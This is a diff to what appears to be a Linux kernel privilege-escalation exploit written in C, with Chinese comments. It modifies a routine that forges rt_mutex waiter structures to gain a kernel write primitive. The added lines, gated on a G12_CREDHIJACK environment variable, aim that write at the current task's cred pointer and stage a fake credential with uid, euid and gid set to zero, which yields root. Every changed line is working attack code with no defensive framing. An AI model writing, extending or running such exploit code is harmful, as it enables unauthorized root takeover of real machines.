@@ -2749,8 +2749,16 @@ static void stamp_waiter(void)
             *(uint64_t *)(buf + 0x40) = 0;      /* lk+0x18 rb_leftmost = 0 */
             *(uint64_t *)(buf + 0x48) = 0;      /* lk+0x20 owner = 0 */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
-            *(uint64_t *)(buf + 0x88) = 0;      /* waiter.rb_right = 0 */
+            *(uint64_t *)(buf + 0x88) = 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
+            if (getenv("G12_CREDHIJACK")) {     /* ★A577: 目标换成 task->cred，写入值换成假 cred 地址 */
+                uint64_t _fake = _bufa + 0xE0UL;
+                *(uint64_t *)(buf + 0x80) = _fake;                 /* 写入值 = 假 cred 地址 */
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + 0x7f8ULL;   /* 目标 = task->cred */
+                { char _cb[128]; snprintf(_cb, sizeof _cb, "credhijack val=%llx tgt=%llx fake=%llx",
+                    (unsigned long long)_fake, (unsigned long long)((uint64_t)g_task + 0x7f8ULL),
+                    (unsigned long long)_fake); mark(_cb); }
+            }
             *(uint64_t *)(buf + 0x98) = 0;      /* pi_tree.pc */
             *(uint64_t *)(buf + 0xA0) = 0;
             *(uint64_t *)(buf + 0xA8) = 0;
@@ -2764,6 +2772,13 @@ static void stamp_waiter(void)
             { char _hb[160]; snprintf(_hb, sizeof _hb,
                 "hijack lk=%llx proto=%llx tgt=%llx", (unsigned long long)_lk2,
                 (unsigned long long)_proto, (unsigned long long)_tgt); mark(_hb); }
+            /* ★A577: 在盖章区尾部布置假 cred（uid/euid/gid 全 0，usage=1） */
+            { int _z; for (_z = 0; _z < 0x60; _z++) *(unsigned char *)(buf + 0xE0 + _z) = 0;
+              *(uint32_t *)(buf + 0xE0) = 1;        /* cred->usage */
+              *(uint32_t *)(buf + 0xE0 + 4) = 0;    /* uid */
+              *(uint32_t *)(buf + 0xE0 + 0x14) = 0; /* euid */
+              *(uint32_t *)(buf + 0xE0 + 0x18) = 0; /* gid */
+              mark("fakecred-staged"); }
         }
     }
 
@@ -2891,6 +2906,13 @@ static void stamp_waiter(void)
                 if (_lim > 0x08 + 8) *(uint64_t *)(img + 0x08) = _pr4;   /* waiter.pc */
                 if (_lim > 0x10 + 8) *(uint64_t *)(img + 0x10) = 0;      /* rb_right = 0 */
                 if (_lim > 0x18 + 8) *(uint64_t *)(img + 0x18) = _tg4;   /* rb_left = 目标 */
+                if (getenv("G12_CREDHIJACK")) {   /* ★A577: 写 task->cred = 假 cred 地址 */
+                    uint64_t _fake = g_stack_base + 0x3c60UL + 0xE0UL;
+                    if (_lim > 0x18 + 8) *(uint64_t *)(img + 0x18) = (uint64_t)g_task + 0x7f8ULL;
+                    if (_lim > 0x08 + 8) *(uint64_t *)(img + 0x08) = _fake;
+                    { char _cb[128]; snprintf(_cb, sizeof _cb, "credhijack tgt=%llx val=%llx",
+                        (unsigned long long)((uint64_t)g_task + 0x7f8ULL), (unsigned long long)_fake); mark(_cb); }
+                }
                 if (_lim > 0x38 + 8) *(uint64_t *)(img + 0x38) = (uint64_t)g_task;  /* task */
                 if (_lim > 0x40 + 8) *(uint64_t *)(img + 0x40) = _lk4;   /* lock */
                 if (_lim > 0x48 + 4) *(uint32_t *)(img + 0x48) = 110;    /* prio */
